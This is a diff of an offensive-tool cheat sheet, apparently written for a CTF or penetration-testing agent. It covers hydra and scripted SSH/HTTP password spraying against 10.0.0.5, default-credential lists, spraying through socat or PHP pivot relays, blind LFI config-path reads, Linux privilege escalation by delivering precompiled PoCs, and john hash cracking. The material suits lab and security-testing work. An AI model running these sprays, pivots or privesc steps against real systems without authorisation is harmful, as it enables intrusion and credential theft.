@@ -19,30 +19,32 @@ WORDLISTS (/usr/share/wordlists/)
 CREDENTIAL TESTING & HASHES
   python3 /opt/suisei-skills/password-spray-fuzz/scripts/cred_fuzz_gen.py --users admin,zhangsan --products dify,oa --tier 1k --out-passwords ./artifacts/pws.txt --out-pairs ./artifacts/spray_pairs.txt
   python3 /opt/suisei-skills/password-spray-fuzz/scripts/ssh_spray.py 10.0.0.5 --pairs ./artifacts/spray_pairs.txt [--stop-on-hit --out-hits ./artifacts/ssh_hits.txt]
-  - `ssh_spray.py`: paramiko reuse (5/conn), `--auth-timeout 15`, `CIRCUIT_OPEN` cooldown, admin->root, `--threads 2` (<=2 via relay); see `/opt/suisei-skills/password-spray-fuzz/SKILL.md`.
-  - PIVOT/INTERNAL: generate pairs via `cred_fuzz_gen.py` first; relay via `socat`/PHP (`--threads <= 2`); NEVER run high-rps floods inside a shared pivot container.
+  python3 /opt/suisei-skills/config-path-fuzz/scripts/config_path_gen.py --dirs <dirs> --stems <ContextSeeds> --max 300 --out ./artifacts/cfg_paths.txt
+  - `ssh_spray.py`: paramiko reuse, `--auth-timeout 15`, `CIRCUIT_OPEN`, admin->root, `--threads 2` (relay<=2); see `/opt/suisei-skills/password-spray-fuzz/SKILL.md`.
+  - PIVOT/INTERNAL: gen pairs via `cred_fuzz_gen.py`; relay `socat`/PHP (`--threads <= 2`); avoid floods on shared pivots.
+  - Blind file-read/LFI: read `/opt/suisei-skills/config-path-fuzz/SKILL.md`, calibrate oracle, batch-read `cfg_paths.txt`.
   - BEFORE spray: probe limits (`time ssh-keyscan` + `head -n 24`), tune `--threads/--backoff` (caps: 4 direct / 2 relay), record `probe/cred/<service>`.
   hydra -L ./users.txt -P /usr/share/wordlists/passwords/common-100.txt -t 8 -f ssh://10.0.0.5:22
   hydra -C /usr/share/wordlists/default-creds/all.txt -t 8 -f ssh://10.0.0.5:22
   hydra -l admin -P /usr/share/wordlists/passwords/common-1k.txt -t 8 -f -s 8080 10.0.0.5 http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"
-  - `-C` excludes `-L`/`-P`; `http-post-form` takes 3 `:` parts `"/path:params:fail_text"` (check real fail text; 401=Basic auth); pass port via `-s <port>`, escape `:` as `\:`; set `-t <= 8`, `-f`, 1 service/run (`-W` if rate-limited); known pair -> `sshpass`/`paramiko`.
+  - `-C` excludes `-L`/`-P`; `http-post-form` uses 3 `:` fields `"/path:params:fail"` (401=Basic; escape `:` as `\:`); `-s <port> -t <= 8 -f` (`-W` rate-limit); known pair -> `sshpass`/`paramiko`.
   - If <= 10 usernames are known (e.g. `ssh_users.txt`, employee list), test all (`-L ./users.txt`) rather than one user; print only hits + total count.
   john --wordlist=/usr/share/wordlists/passwords/common-10k.txt --format=raw-md5 ./hashes.txt   # --show / --list=formats
   - Formats: raw-md5 raw-sha1 md5crypt nt raw-sha256 sha512crypt bcrypt (*2john); record plaintext + wordlist.
 
 LINUX PRIVESC
-  低权限 shell → root: 先读 /opt/suisei-skills/linux-exploit-suggester/SKILL.md (privesc_enum.sh 纯 sh 枚举错配面 → LES 内核评估 → poc_build.sh 本地化 PoC 静态预编译投递, 目标仅需 sh/base64/tar, 不依赖 python/gcc)
+  低权限 shell → root: 先读 /opt/suisei-skills/linux-exploit-suggester/SKILL.md (privesc_enum.sh → LES → poc_build.sh 静态预编译投递, 目标仅需 sh/base64/tar)
 
 NETWORK & CLIENTS
   nmap -sT -Pn --top-ports 1000 --max-retries 2 <internal-ip>   # never scan entry /24
   nc -nv <h> <p> / socat - TCP:<h>:<p> / tcpdump -nn -i any -c 50 port <p> / curl -sS -i --max-time 8 <url> / openssl s_client -connect <h>:<p> -servername <h>
-  - PHP pivot relay (when container lacks ssh/python): use a lightweight socket relay (`stream_socket_server` + `stream_select`), cap external `hydra`/`paramiko` concurrency to `-t 2`, and close upstream sockets cleanly per attempt.
+  - PHP pivot relay (if no ssh/python): `stream_socket_server`+`stream_select`, cap `-t 2`, close sockets cleanly per attempt.
   ssh / sshpass / ftp / smbclient / ldapsearch / mysql / psql / redis-cli / sqlite3
 
 OCR, MEDIA, ARCHIVES & BINARY
   OCR/Stego: python3 /opt/suisei-skills/captcha-solver/scripts/preprocess_captcha.py ./cap.png --ocr / solve_captcha.py ./cap.bmp --template dot_matrix_wave --prefix RB- --length 8 --charset hex / tesseract ./cap.png stdout --psm 7 / zbarimg --quiet --raw / exiftool -j -G1 -a / identify -verbose / pngcheck -cvt / steghide / outguess / foremost / ent
   Archives/Text: file / xxd | head -n 40 / rg / jq / binwalk / unsquashfs / 7z / unzip / tar / bsdtar / cabextract / lz4 / zstd / xz
-  Binary/Debug: readelf -hW / objdump -Mintel -d / strings -tx / checksec --output=json --file=./chall / patchelf / elfutils / gdb --batch -q -ex "set pagination off" -ex "info functions" / strace / ltrace -f -s 512 -o ./artifacts/*.log / upx -t/-d / yara / gcc -shared -fPIC / g++ / nasm / make
+  Binary/Debug: readelf -hW / objdump -Mintel -d / strings -tx / checksec --output=json --file=./chall / patchelf / elfutils / gdb --batch -ex "info functions" / strace / ltrace -f -o ./artifacts/*.log / upx -t/-d / yara / gcc -shared -fPIC / g++ / nasm / make
 
 PYTHON (/opt/ctf-venv on PATH)
   Web/Auth: requests, httpx, beautifulsoup4, lxml, pyjwt, flask-unsign
